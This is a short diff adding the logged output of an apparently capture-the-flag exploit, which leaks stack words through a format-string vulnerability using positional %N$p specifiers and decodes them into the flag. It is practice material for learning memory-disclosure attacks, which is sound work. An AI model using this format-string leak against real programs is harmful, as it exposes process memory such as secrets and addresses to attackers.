@@ -1,0 +1,9 @@
+[*] Leak stack words 6..30 with positional %N$p (args 1-5 are registers on x86-64)
+    %8$p = 0x7265707b47414c46   -> b'FLAG{per'
+    %9$p = 0x725f705f746e6563   -> b'cent_p_r'
+    %10$p = 0x6568745f73646165   -> b'eads_the'
+    %11$p = 0xa7d6b636174735f    -> b'_stack}\n'
+    %16$p = 0xa7024363125        -> b'%16$p\n\x00\x00'
+[*] Little-endian words joined in order
+    leaked text: b'FLAG{percent_p_reads_the_stack}\n%16$p\n\x00\x00'
+[+] FLAG: FLAG{percent_p_reads_the_stack}
